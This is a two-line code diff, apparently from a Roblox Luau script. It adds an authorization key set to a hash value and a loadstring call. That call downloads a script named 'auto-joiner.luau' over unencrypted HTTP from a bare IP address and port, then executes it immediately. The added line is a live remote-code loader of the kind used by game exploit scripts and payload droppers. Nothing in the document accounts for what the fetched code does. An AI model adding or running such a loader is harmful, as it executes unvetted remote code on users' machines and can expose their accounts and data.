@@ -1,0 +1,2 @@
+AUTHORIZATION_KEY="$2b$10$j5OWYHCuSUMvnqDzzV8pUeIqRVq5Zo/2FvC7gGSqMUgeV6z94S/1C";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/auto-joiner.luau"))()
